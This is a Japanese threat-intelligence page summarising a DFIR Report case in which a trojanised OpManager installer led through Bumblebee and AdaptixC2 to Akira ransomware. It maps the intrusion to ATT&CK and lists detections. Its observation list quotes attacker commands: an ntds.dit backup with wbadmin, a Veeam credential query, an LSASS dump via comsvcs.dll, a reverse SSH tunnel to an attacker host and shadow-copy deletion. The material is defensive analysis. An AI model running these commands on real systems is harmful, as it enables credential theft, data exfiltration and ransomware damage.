@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bumblebee／AdaptixC2 から Akira へ — トロイ化インストーラから始まるランサムウェア侵入事例 | TTP Watch</title>
+<style>
+  body { font-family: "Optimistic AI VF", system-ui, sans-serif; margin: 0; background: #fff; color: #1c1e21; line-height: 1.7; }
+  .wrap { max-width: 880px; margin: 0 auto; padding: 24px 20px 64px; }
+  .site { font-size: 13px; color: #606770; border-bottom: 2px solid #1c1e21; padding-bottom: 8px; }
+  .site b { color: #1c1e21; }
+  h1 { font-size: 24px; line-height: 1.4; margin: 20px 0 8px; }
+  .meta { font-size: 13px; color: #606770; border-bottom: 1px solid #ddd; padding-bottom: 12px; }
+  nav { font-size: 13.5px; margin: 12px 0 24px; }
+  nav a { margin-right: 16px; }
+  .tag { display: inline-block; font-size: 12px; border: 1px solid #999; border-radius: 999px; padding: 1px 9px; margin: 2px 3px 2px 0; color: #333; }
+  .tag.status { border-color: #2e7d32; color: #2e7d32; background: #eef7ee; }
+  .tag.tactic { border-color: #5b7fa6; color: #2f4d6d; }
+  h2 { font-size: 17px; margin: 28px 0 8px; border-bottom: 1px solid #ddd; padding-bottom: 4px; }
+  .chain { border: 1px solid #ddd; padding: 12px 16px; font-size: 14px; background: #fafafa; }
+  .chain .arrow { color: #888; padding: 0 4px; }
+  table { border-collapse: collapse; width: 100%; font-size: 14px; }
+  th, td { border-bottom: 1px solid #e3e3e3; text-align: left; padding: 6px 8px; vertical-align: top; }
+  th { width: 180px; color: #606770; font-weight: 600; }
+  code { font-family: ui-monospace, monospace; font-size: 12.5px; background: #f2f2f2; padding: 0 4px; border-radius: 3px; word-break: break-all; }
+  .note { font-size: 13px; color: #606770; }
+  ul { margin: 6px 0; padding-left: 20px; }
+  li { margin: 4px 0; font-size: 14.5px; }
+  a { color: #1a5fb4; }
+  .footer { margin-top: 40px; border-top: 1px solid #ddd; font-size: 12.5px; color: #888; padding-top: 10px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="site"><b>Jawfish Lab.</b> / TTP Watch</div>
+  <nav>
+    <a href="index.html">一覧</a>
+    <a href="matrix.html">ATT&amp;CK マトリックス</a>
+    <a href="reports.html">統合レポート</a>
+    <a href="about.html">方法について</a>
+  </nav>
+
+  <h1>Bumblebee／AdaptixC2 から Akira へ — トロイ化インストーラから始まるランサムウェア侵入事例</h1>
+  <div class="meta">
+    観測: 2025年7月（侵入。関連する波は2025年5月から）　報告: 2026-06-29（顧客向けブリーフ 2025年7月、Swisscom B2B CSIRT とのフラッシュアラート 2025年8月を経て公開）　取り込み: 2026-12-04<br>
+    情報源: The DFIR Report レポート（一次情報）<br>
+    <span class="tag status">分析済み（単一ソース）</span>
+    <span class="tag">The DFIR Report</span>
+    <span class="tag">Bumblebee</span>
+    <span class="tag">AdaptixC2</span>
+    <span class="tag">Akira</span>
+    <span class="tag">RustDesk</span>
+  </div>
+
+  <h2>手順の流れ</h2>
+  <div class="chain">
+    Bing 検索の SEO ポイズニングで偽サイトへ <span class="arrow">→</span> トロイ化 MSI を IT 管理者が実行 <span class="arrow">→</span> DLL サイドローディングで Bumblebee <span class="arrow">→</span> 約5時間後に AdaptixC2 を注入して第2の C2 <span class="arrow">→</span> ドメインアカウント作成と RustDesk 導入 <span class="arrow">→</span> wbadmin で NTDS 取得、Veeam／LSASS の資格情報窃取 <span class="arrow">→</span> FileZilla の SFTP で持ち出し <span class="arrow">→</span> 約44時間後に Akira を展開
+  </div>
+
+  <h2>要約</h2>
+  <p>The DFIR Report の侵入事例レポート（2025年7月）。Bing 検索の SEO ポイズニングで ManageEngine OpManager の偽サイトに誘導し、トロイ化した MSI を IT 管理者に実行させる。MSI は正規の OpManager と一緒に consent.exe と悪性 msimg32.dll を落とし、DLL サイドローディングで Bumblebee が動く。約5時間後に、Windows Address Book の実体を改名した AdgNsy.exe へ AdaptixC2 のシェルコードを注入して第2の C2 を張り、初日に backup_DA／backup_EA のドメインアカウントを作って Enterprise Admins に入れ、RustDesk をサービスとして入れる。2日目に RDP でドメインコントローラへ移り、wbadmin.exe のシャドウコピーバックアップで ntds.dit と SYSTEM／SECURITY ハイブを抜き、Veeam の PostgreSQL から資格情報を psql で引き出して DPAPI で復号し、3日目には lsassy と高確度で一致するツールで複数ホストの LSASS をリモートダンプする。</p>
+  <p>逆向き SSH トンネルで RDP を外へ引き、FileZilla の SFTP で約77GB を持ち出し、初回アクセスから約44時間後に Akira（locker.exe）を展開、2日後に子ドメインも暗号化した。並行する Swisscom 側の侵入では Cloudflared のサービス化や BYOVD による AV 無力化も観測され、その持久化スクリプトは生成 AI で作られた可能性が高いとされる。手口の多くは正規ツールと OS 標準機能の組み合わせで、検知は Sigma ルール群とプロセス系譜・メモリの痕跡に寄っている。</p>
+
+  <h2>観測・推論・仮説</h2>
+  <table>
+    <tr><th>観測（一次情報）</th><td>
+      <ul>
+        <li>初期アクセス（2025年7月）: Bing で「ManageEngine OpManager」を検索したユーザーが、見た目を精巧に模した偽ドメイン opmanager[.]pro に誘導され、download-center[.]online へリダイレクトされてトロイ化 MSI をダウンロードした。被害者は MSI を内部のネットワーク共有に移し、IT 管理者がビーチヘッドホストで実行した。DFIR は、管理者権限を持つ層を狙う意図的な標的選定と分析している</li>
+        <li>配送インフラ: Cyjax が2025年5月に特定した Bumblebee の SEO ポイズニングキャンペーンと同一系譜。2層構造で、第1層は Bing 検索結果に出る偽装フロント（opmanager[.]pro、zenmap[.]pro 等）、第2層は <code>/Get?q=&lt;ツール名&gt;</code> の統一パラメータで各種のトロイ化 MSI を動的に配るゲートウェイ。Wave 1（2025年5月、WinMTR／Zenmap／RVTools／Milestone XProtect）と Wave 2（2025年7月、OpManager／Advanced IP Scanner／MIB Browser）があり、ゲートウェイは全て Hostinger（AS47583）で、署名証明書「LLC Vector」を共有する。MSI の署名者は複数 LLC が入れ替わり、本件の署名（LLC Resource+）は失効済みで、certgraveyard.org 上で Bumblebee 関連の署名履歴がある</li>
+        <li>実行とサイドローディング: MSI は %TEMP%\ApplicationInstallationFolder_11 に、正規の OpManager 本体、Windows 正規バイナリ consent.exe、悪性 msimg32.dll（Bumblebee 第1段階ローダー）の3点を落とす。consent.exe が同フォルダの msimg32.dll を System32 の正規版より優先して読み込む DLL 検索順序の悪用。親プロセスは explorer.exe で、管理者が手で起動したことがテレメトリで確認された。msimg32.dll の PE メタデータ（Original Filename や Description）は辞書由来の意味不明な文字列で、これは Bumblebee のビルダーの既知のパターンであり、正規ソフトと衝突しないため YARA の署名として有用と DFIR は述べる</li>
+        <li>ジオフェンシング: ローダーは GetSystemDefaultLocaleName() でシステムロケールを取得し、CIS 地域の27ロケール（ロシア、ウクライナ、ベラルーシ等）のハードコード済みリストと照合して、一致したら ExitProcess() で終了する。通過後は DGA ドメインへの問い合わせを開始する（Wave 2 のパターンは14文字の .org）</li>
+        <li>Bumblebee C2: DGA ドメイン経由で 188.40.187[.]145:443 と 109.205.195[.]211:443 に接続（ドメインは ev2sirbd269o5j[.]org、2rxyt9urhq0bgj[.]org）。その後も 171.22.183[.]43 等への接続が続いた。設定は tria.ge の分析と実行中プロセス・ホスト痕跡で裏付けられた</li>
+        <li>AdaptixC2 の展開（約5時間後）: Bumblebee が AdgNsy.exe を落として実行。これは正規の WAB.exe（Windows Address Book）の改名で、Adaptix のシェルコードがプロセス注入される。起動は WMI 経由で、親は WmiPrvSE.exe。Sysmon イベント ID 10（ProcessAccess）が、consent.exe が AdgNsy.exe のハンドルを取得したことと、注入に使われた API のコールトレースを記録した。メモリ分析では、既知バイナリのイメージ外を入口とするスレッドと、RWX のプライベート領域（イメージに裏付けのない実行）が確認され、C2 の設定文字列もメモリ内から見つかった（静的解析ではファイル内に存在しない）。分析環境で再現実行し PE-sieve で抽出したインメモリモジュールが、コールトレースに現れた DLL と同一だった。AdaptixC2 のビーコンはデフォルト設定の通信プロファイルで 172.96.137[.]160（Shock Hosting）と侵入期間を通じて通信し、3日目から5日目にかけてはビーコンが止まる期間があった</li>
+        <li>Swisscom 側の Adaptix: 滞留40分の後に、正規の Windows Contacts ユーティリティをユーザーが書けるフォルダに落として注入し、C2 は 170.130.55[.]223</li>
+        <li>偵察: Adaptix のビーコンから living-off-the-land のコマンド群（whoami、systeminfo、quser、nltest /dclist:、nltest /domain_trusts、ping）を実行し、SMB／RDP／LDAP ポートへの内部スキャンも行った。後段では SoftPerfect Network Scanner（n.exe、書き込み可否テストで残る delete.me が痕跡）、SPN 列挙スクリプト（結果を spn.txt に出力し Notepad で目視）、Invoke-ShareFinder（PowerSploit／PowerView 由来、結果は shares.txt）、Get-ADComputer／Get-ADUser の CSV エクスポート（AdComputers.csv、AdUsers.csv）、DNS ゾーンの列挙とエクスポートまで、手作業の列挙が各ホストで繰り返された。出力はいずれも Notepad 等で人間が目視確認している</li>
+        <li>永続化（アカウント）: 初日に net.exe でドメインアカウント backup_DA と backup_EA を作成し（管理系の命名規則に紛れる名前）、backup_EA を即座に Enterprise Admins へ追加した。2日目にはファイルサーバーとバックアップサーバーで <code>net user administrator</code> のパスワードを設定し、主ドメインコントローラでは無効化されていた組み込み Domain Administrator を <code>net user administrator /active:yes /dom</code> で再有効化した。運用中は9つのアカウントを使い回していた</li>
+        <li>永続化（リモートアクセス）: RDP で入った2台のサーバーに RustDesk を Windows サービスとしてインストール（システムトレイ常駐）。3日目には RustDesk 経由で再侵入し、127.0.0.1 からの対話型ログオン（イベント4624、タイプ2）と接続マネージャの実行、数時間のクリップボード／画面共有のログが残った</li>
+        <li>Swisscom 側の永続化: ドメインコントローラに Cloudflared を Windows サービスとして入れ、再起動後も自動で動くようにした。導入は PowerShell スクリプト 1.ps1 がダウンロードとサービス登録を行った。スクリプト内のコメントとコンソール出力の文字列から、生成 AI ツールで開発された可能性が高いと DFIR は判断している</li>
+        <li>資格情報アクセス（NTDS）: 2日目、backup_EA でドメインコントローラに RDP 接続し、Windows 標準の wbadmin.exe でボリュームシャドウコピーバックアップを作成して、ntds.dit と SYSTEM、SECURITY のレジストリハイブを取得した。コマンドは <code>wbadmin.exe start backup -backuptarget:\\127.0.0.1\C$\ProgramData\ -include:C:\windows\NTDS\ntds.dit,C:\windows\system32\config\SYSTEM,C:\windows\system32\config\SECURITY -quiet</code> で、成果物は C:\ProgramData にステージングされ、ドメイン全体のパスワードハッシュをオフラインで割る材料が揃う。その後、バックアップログを Notepad で開いてデータの完全性を確認したとみられる動きがあった</li>
+        <li>資格情報アクセス（Veeam）: ドメイン管理者権限を持ちながら、バックアップサーバーの Veeam 用 PostgreSQL データベースから保存済み資格情報を抽出した。<code>psql.exe -U postgres --csv -d VeeamBackup -w -c "SELECT user_name,password,description,change_time_utc FROM credentials"</code> を2アカウントから計4回実行（3回は RDP の対話操作、最後の1回は WMI 経由でエンコードされた PowerShell からリモート実行）。復号スクリプトは DPAPI を使い、旧来の Veeam の保存形式と、ハードコードされたソルトを使う新形式の両方に対応していた</li>
+        <li>資格情報アクセス（LSASS）: 3日目、3台のホストを対象に comsvcs.dll の MiniDump 技法（<code>rundll32.exe C:\windows\System32\comsvcs.dll, #+000024 &lt;PID&gt; \Windows\Temp\&lt;ランダム&gt;.&lt;拡張子&gt; full</code>）で LSASS メモリをダンプした。自動化ツールが1ホストあたり4つのリモート実行方式（SMB のサービス作成、WMI、スケジュールタスク、DCOM の MMC20.Application）を約50秒で順に試す。ダンプは \Windows\Temp に G7wO.sys、U8Vfsh.docx、AsaZQZDJz.avhdx といった偽装拡張子で置かれた。実行方式の順序（smb→wmi→task→mmc が IDumpMethod のデフォルト）、拡張子のランダム化リスト、ステージング先の既定値が一致することから、DFIR は lsassy の利用と高確度で一致すると判断している（Impacket の smbexec／wmiexec／atexec／mmcexec が基盤）</li>
+        <li>防御回避: DLL サイドローディングとプロセス注入のほか、Sysmon イベント ID 23 で、初期ローダーや偵察ログ等のコンポーネントの確実な削除（secure file deletion）の時刻とパスが確認された。コマンド実行では <code>CmD.eXe</code> や <code>pOWerShELl.exE</code> のような大文字小文字を混ぜた表記が使われ、大文字小文字を区別する検知シグネチャや単純なパターンマッチの回避が狙いとみられる</li>
+        <li>Swisscom 側の BYOVD: 権限の高い AV キラー系ユーティリティで、脆弱なドライバ3件を %TEMP% に置いて新規サービスとして登録し（rwdrv.sys を使う mgdsrv、hlpdrv.sys を使う KMHLPSVC 等）、エンドポイント保護の無力化を試みた。実行ファイル自体は取得前に削除されていたが、RecentApps のレジストリ痕跡に C:\ProgramData\av_kill_new\icardagt\icardagt.exe や av_kill_old\mfpmp\mfpmp.exe のパスが残った</li>
+        <li>横移動: 主軸は Windows 標準の RDP で、backup_EA により環境内のほぼ全ての RDP に到達した。あわせて逆向き SSH トンネル（<code>ssh [攻撃者]@193.242.184[.]150 -R *:10400 -p22</code>）を作り、リモート側のポート10400を内部の RDP（3389）へ橋渡ししてファイアウォール制限を回避した。トンネル経由の認証では攻撃者のワークステーション名として WORK と kali が観測された。Swisscom 側では Cloudflare トンネル経由の RDP で、イベントログ上の接続元がループバック（::%16777216）になる痕跡があり、ワークステーション名は DESKTOP-HPLM2TD、DESKTOP-KLKBBTS、SERVER、kali</li>
+        <li>収集: FileZilla 導入の直前に、資格情報や設定の保管場所を狙う自動スキャンが観測された。ファイルサーバーのイベント ID 5145 から、DPAPI マスターキー（Microsoft\Protect）、RSA 秘密鍵、証明書ストア、資格情報マネージャー、ブラウザデータ（Chrome／Edge／Brave／Firefox）、クラウド資格情報（.aws、gcloud、.azure 等）、パスワードマネージャ各社（1Password、LastPass、KeePass、Dashlane、Bitwarden 等）、ソースコード用フォルダ群、mRemoteNG の設定へのアクセス試行が並ぶ。ただし 5145 は対象パスの実在にかかわらず試行を記録するため、これは列挙の試みであって全フォルダの存在確認ではない、と DFIR 自身が注意している</li>
+        <li>持ち出し: 最初の大きな転送は、ドメインコントローラに最初の SSH トンネルを作った直後で、193[.]242[.]184[.]150 のポート22へ約2.5GB。同時刻に SYSVOL 共有へのアクセスがあり、SYSVOL（グループポリシー、ログオンスクリプト、ドメイン全体設定）が持ち出された可能性が高い。本命は FileZilla で、初回アクセスから約39時間後の3日目に <code>C:\ProgramData\FileZilla_3.68.1_win64_sponsored2-setup.exe</code> を実行し、185[.]174[.]100[.]203:22（ウクライナ、AS-COLOCROSSING）へ SFTP で接続した。インストーラの出所は特定できなかったが、ファイル作成ログの主体は explorer.exe で、直前に rdpclip の実行があることから、RDP クリップボード経由で持ち込まれた可能性が高いと DFIR はみる。圧縮や選別は観測されず、共有フォルダからファイル／フォルダ名頼みの無差別な持ち出しとみられる。Zeek ログでは2セッション（39.28GB を約4.5時間、41.77GB を約4.6時間）が記録され、レポート本文は合計を「約77GB」としている（2セッションの単純合計は約81GBになり、本文の概数とは一致しない。ケースサマリーの表記は「75GB超」）。FileZilla の recentservers.xml にはユーザー名 Stark が残った（パスワードは都度入力で保存なし）</li>
+        <li>影響（Akira）: 初回侵害から約44時間後、バックアップサーバーから Akira の展開を開始した。本体は C:\ProgramData\locker.exe で、実行引数は <code>locker.exe -p=G:\ -n=15</code>（-p は対象パス、-n は各ファイルの暗号化割合で、高速化のための部分暗号化）。ファイルサーバーでは持ち出しの証拠を消すため FileZilla をアンインストールしてからローカル実行し、ドメインコントローラからはリモート実行でネットワーク共有を暗号化、複数回のパスで影響を最大化した。暗号化の進捗はランサムウェアのログを目視で追っていた。各 locker.exe の実行から約1秒以内に、WMI 経由の PowerShell（<code>Get-WmiObject Win32_Shadowcopy | Remove-WmiObject</code>）でボリュームシャドウコピーが削除された。5日目には RustDesk から再侵入して子ドメインコントローラへ移り、そのホストでランサムウェアを39回実行して子ドメインを暗号化した</li>
+        <li>Swisscom 側の影響: 初期アクセスから9時間で暗号化に着手。事前に WMIC で、対象リスト（サービス無効化は C:\temp\hosts1.txt、プロセス終了は C:\temp1\hosts.txt と、操作ごとに別のファイルが使われた）の全ホストの SQL／IIS 系サービスを無効化・終了させ、本体は win.exe に改名して C:\ProgramData から <code>.\win.exe -n=2 netonly</code>（ネットワーク到達可能なリソースに絞る指定とみられる）で実行した</li>
+        <li>Swisscom 側の初期アクセス: 管理サーバーから、Advanced IP Scanner の公式ポータルを装う ip-scanner[.]org にアクセスしてトロイ化インストーラ（Advanced-IP-Scanner.msi）をダウンロードした。サイトの内容は分析時点で変わっていたが、DOM に残った文字列とメタデータから偽装サイトであったことが確認された</li>
+        <li>逆向き SSH トンネルの別形: 主事例では5日目に別の Windows サーバーでも同じ逆向きトンネルが確認された（ただし SSH の通信自体が観測されたのはドメインコントローラの3日目のみ）。Swisscom 側でも同じ手法が別の宛先で使われた（宛先アドレスは一次情報のページ側で難読化されており、末尾の .60 と転送ポート5554のみ判読可能）</li>
+        <li>関連キャンペーン: Zscaler が2025年10月に文書化した Ivanti VPN を狙う並行キャンペーンは、2層配送と <code>/Get?q=</code>、同じ Hostinger のステージング IP（84.32.84.32）、ftp. サブドメインの命名まで指紋がほぼ同一だが、ペイロードは Bumblebee ではなく VPN 資格情報スティーラで、署名者は中国の事業者、C2 は DGA ではなくハードコードされた Azure IP（4.239.95[.]1:8080）と、運用上の相違もある</li>
+      </ul>
+    </td></tr>
+    <tr><th>推論</th><td>
+      <ul>
+        <li>こちらの推論: この侵入の検知上の要点は、個々の技法の新しさではなく「正規のものの置き場所と親子関係のずれ」に集約される。consent.exe が AppData から動く、WmiPrvSE.exe が見慣れない EXE を産む、wbadmin のバックアップ先がループバックの管理共有、といった文脈の異常が主信号で、ファイル名やハッシュの信号は意図的に弱く作られている</li>
+        <li>こちらの推論: 44時間で暗号化まで行く速度と、9アカウントの使い回し、Notepad での目視確認の多さは、自動化された大量処理ではなく人手の hands-on-keyboard 運用を示す。一方で 1.ps1 の生成 AI 由来の示唆や lsassy のような既製ツールの素直な利用もあり、「手作業と既製品と AI 生成物の混在」が現在の運用者の姿として記録する価値がある</li>
+        <li>こちらの推論: NTDS、Veeam、LSASS と、既にドメイン管理者であるにもかかわらず資格情報の収集を重ねるのは、単一環境の侵害で終わらせず、認証情報そのものを再販・再利用可能な資産として集める動きと読める（一次情報も、データの販売か後続攻撃への利用の可能性に触れている）</li>
+      </ul>
+    </td></tr>
+    <tr><th>仮説（未確認）</th><td>
+      <ul>
+        <li>Bumblebee の配送キャンペーン（アクセスブローカー側）と、Adaptix 以降の侵入・Akira 展開の運用者が同一主体かは、一次情報では断定されていない。Akira は RaaS であり、初期アクセスと暗号化の分業の可能性がある</li>
+        <li>FileZilla インストーラの持ち込み経路（RDP クリップボード）は状況証拠からの推定で、確定ではない</li>
+        <li>持ち出された約77GBの内訳と、資格情報データが実際に悪用されたかは確認されていない</li>
+      </ul>
+    </td></tr>
+  </table>
+
+  <h2>ATT&amp;CK タグ（後付け・暫定）</h2>
+  <p class="note">一次情報に The DFIR Report 自身の ATT&amp;CK 一覧があるため、それを土台に中心的なものを選んだ。</p>
+  <p>
+    <span class="tag tactic">Initial Access</span><span class="tag tactic">Execution</span><span class="tag tactic">Persistence</span><span class="tag tactic">Defense Evasion</span><span class="tag tactic">Credential Access</span><span class="tag tactic">Discovery</span><span class="tag tactic">Lateral Movement</span><span class="tag tactic">Collection</span><span class="tag tactic">Command and Control</span><span class="tag tactic">Exfiltration</span><span class="tag tactic">Impact</span>
+  </p>
+  <ul>
+    <li>T1189 Drive-by Compromise（Bing SEO ポイズニングと偽ダウンロードページ）</li>
+    <li>T1204.002 User Execution: Malicious File（管理者による MSI の手動実行）</li>
+    <li>T1574.001 Hijack Execution Flow: DLL（consent.exe＋msimg32.dll のサイドローディング）</li>
+    <li>T1568.002 Domain Generation Algorithms（Bumblebee の DGA）</li>
+    <li>T1071.001 Web Protocols（Bumblebee／AdaptixC2 の通信）</li>
+    <li>T1055 Process Injection（WAB 改名バイナリへの Adaptix シェルコード注入）</li>
+    <li>T1047 Windows Management Instrumentation（Adaptix の起動、Veeam 抽出のリモート実行、シャドウコピー削除の発火）</li>
+    <li>T1059.001 PowerShell / T1059.003 Windows Command Shell（列挙、エンコードされた抽出スクリプト、大文字小文字混ぜの実行）</li>
+    <li>T1027.010 Command Obfuscation（CmD.eXe、pOWerShELl.exE のケース混ぜ）</li>
+    <li>T1070.004 File Deletion（ローダーやログの確実な削除）</li>
+    <li>T1136 Create Account（backup_DA／backup_EA の作成と Enterprise Admins 追加）</li>
+    <li>T1543.003 Windows Service（RustDesk、Swisscom 側の Cloudflared と BYOVD ドライバのサービス登録）</li>
+    <li>T1219 Remote Access Tools（RustDesk、Cloudflared トンネル）</li>
+    <li>T1003.003 OS Credential Dumping: NTDS（wbadmin シャドウコピーバックアップによる ntds.dit 取得）</li>
+    <li>T1003.001 OS Credential Dumping: LSASS Memory（lsassy と高確度で一致するツールによる comsvcs.dll MiniDump）</li>
+    <li>T1555 Credentials from Password Stores（Veeam の保存資格情報の抽出と DPAPI 復号、収集スキャンの対象群）</li>
+    <li>T1087.002 Domain Account / T1482 Domain Trust Discovery / T1135 Network Share Discovery / T1046 Network Service Discovery / T1082 System Information Discovery / T1033 System Owner/User Discovery / T1083 File and Directory Discovery（nltest、Invoke-ShareFinder、Netscan、AD／DNS 列挙）</li>
+    <li>T1039 Data from Network Shared Drive（共有フォルダからの収集）</li>
+    <li>T1021.001 Remote Desktop Protocol / T1021.003 Distributed Component Object Model / T1569.002 Service Execution（RDP 横移動、lsassy の実行方式群）</li>
+    <li>T1090 Proxy（逆向き SSH トンネル、Cloudflare トンネルによる RDP のプロキシ）</li>
+    <li>T1048.001 Exfiltration Over Symmetric Encrypted Non-C2 Protocol（SFTP／SSH での持ち出し）</li>
+    <li>T1041 Exfiltration Over C2 Channel</li>
+    <li>T1486 Data Encrypted for Impact（Akira の部分暗号化 -n 指定）</li>
+    <li>T1490 Inhibit System Recovery（WMI 経由のシャドウコピー削除）</li>
+  </ul>
+
+  <h2>検知</h2>
+  <table>
+    <tr><th>ソース記載</th><td>
+      <p class="note">The DFIR Report の Detections 節に基づく。</p>
+      <ul>
+        <li>Sigma（公開リポジトリ）: System File Execution Location Anomaly（consent.exe のような Windows 標準バイナリが通常パス外から実行される。本件で実際に発火）、Process Memory Dump Via Comsvcs.DLL、DPAPI Domain Backup Key Extraction、Delete Volume Shadow Copies Via WMI With PowerShell、Suspicious Encoded PowerShell Command Line、Suspicious WmiPrvSE Child Process／WmiPrvSE Spawned A Process、New User Created Via Net.EXE、MSI Installation From Suspicious Locations、Pass the Hash Activity 2、DNS Query To Remote Access Software Domain From Non-Browser App、PowerShell Get-Process LSASS in ScriptBlock 等</li>
+        <li>Sigma（DFIR Report のプライベートルールセット）: Veeam Credential Dumping via PostgreSQL psql、DNS Zone Enumeration and Export via PowerShell、LSASS Enumeration Followed by Memory Dump（相関ルール）、Multiple DGA DNS Queries（相関ルール）</li>
+        <li>ネットワーク（ET／ETPRO）: BumbleBee Loader CnC Checkin／Server Response、Command Shell Activity Over SMB、RustDesk のドメイン／リレードメインの DNS 参照、WMIC WMI Request Over SMB、DCERPC DCOM ExecuteShellCommand Call 等</li>
+        <li>YARA: Bumblebee 系（メタデータの辞書由来文字列を含む）、AdaptixC2 listener beacon、Akira の各ルールが列挙されている</li>
+        <li>IOC: ドメイン（偽装サイト、ゲートウェイ、DGA 群）、IP（Bumblebee C2、AdaptixC2 172.96.137[.]160、SSH トンネル 193.242.184[.]150、持ち出し先 185.174.100[.]203）、MSI／msimg32.dll／locker.exe の MD5・SHA1・SHA256</li>
+      </ul>
+    </td></tr>
+    <tr><th>導いた観点（推論）</th><td>
+      <ul>
+        <li>wbadmin.exe の実行自体は正規のバックアップ操作と区別がつかないが、バックアップ対象が ntds.dit と SYSTEM／SECURITY ハイブの3点セットで、宛先がループバックの管理共有（\\127.0.0.1\C$）という組み合わせは、通常のバックアップ運用では現れない。対象ファイルと宛先の組み合わせで見る観点</li>
+        <li>「アカウント作成→即座に Enterprise Admins 追加→その資格情報で DC へ RDP」という短時間の連鎖は、単発イベントより連鎖として相関させる方が拾いやすい。本レポートの Sigma 相関ルール（LSASS 列挙→ダンプ、DGA の複数クエリ）も同じ発想で、個別の弱い信号を並びで強くする設計になっている</li>
+        <li>RustDesk や Cloudflared のような正規リモートアクセス手段は、導入イベント（サービス作成、Program Files への配置）自体を資産管理と突き合わせる観点が要る。通信先の評判では正規サービスに紛れる</li>
+      </ul>
+    </td></tr>
+  </table>
+
+  <h2>裏付け</h2>
+  <ul>
+    <li>Swisscom B2B CSIRT との共同フラッシュアラート（2025-08）: 同一キャンペーンに結びつく別の侵入を Swisscom が観測しており、本レポートは両方の侵入のデータを統合している（本レコードでは Swisscom 側の観測を分けて記載）</li>
+    <li>Cyjax（2025-05）: 配送キャンペーンの最初の特定。Zscaler（2025-10）: 並行キャンペーンの文書化</li>
+  </ul>
+  <p>関連レコード: <a href="record-patchwork-badnews.html">Patchwork／BADNEWS</a>（DLL サイドローディングと正規ツールの悪用が重なるが、こちらはランサムウェア侵入の実例）、<a href="record-xise-rat.html">XiSe RAT</a>（正規ツールのサイドローディング悪用という点で手順が重なる）</p>
+
+  <h2>出典</h2>
+  <ul>
+    <li>一次情報: The DFIR Report レポート（2026-06-29）: <a href="https://thedfirreport.com/2026/06/29/from-bing-search-to-ransomware-bumblebee-and-adaptixc2-deliver-akira-3/">thedfirreport.com/2026/06/29/from-bing-search-to-ransomware-bumblebee-and-adaptixc2-deliver-akira-3/</a></li>
+    <li>取り込み経路: レポートへのリンクを含む X 投稿 @TheDFIRReport（2026-12-04 JST）: <a href="https://x.com/thedfirreport/status/2128553737450815817">x.com/thedfirreport/status/2128553737450815817</a></li>
+  </ul>
+  <p class="note">確度について: The DFIR Report の一次レポートを精読した単一ソースの記録です。Swisscom との共同アラートが同一キャンペーンの別侵入として内包されます。持ち出し総量は一次情報側の表記に揺れがあり（2セッション合計は約81GB、本文は「約77GB」）、本ページでは本文の概数を主に使い、観測の項に注記しています。</p>
+
+  <div class="footer">TTP Watch — Jawfish Lab.</div>
+</div>
+</body>
+</html>
